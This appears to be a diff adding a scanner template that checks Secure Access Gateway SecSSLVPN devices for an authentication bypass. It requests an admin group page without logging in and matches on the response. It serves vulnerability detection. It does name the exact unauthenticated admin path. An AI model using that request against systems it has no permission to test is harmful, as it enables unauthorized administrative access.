@@ -1,0 +1,28 @@
+id: secsslvpn-auth-bypass
+info:
+  name: Secure Access Gateway SecSSLVPN - Authentication Bypass
+  severity: high
+  tags:
+  - secsslvpn
+  - auth-bypass
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/admin/group/x_group.php?id=1'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - group_action.php
+    - anonymous
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
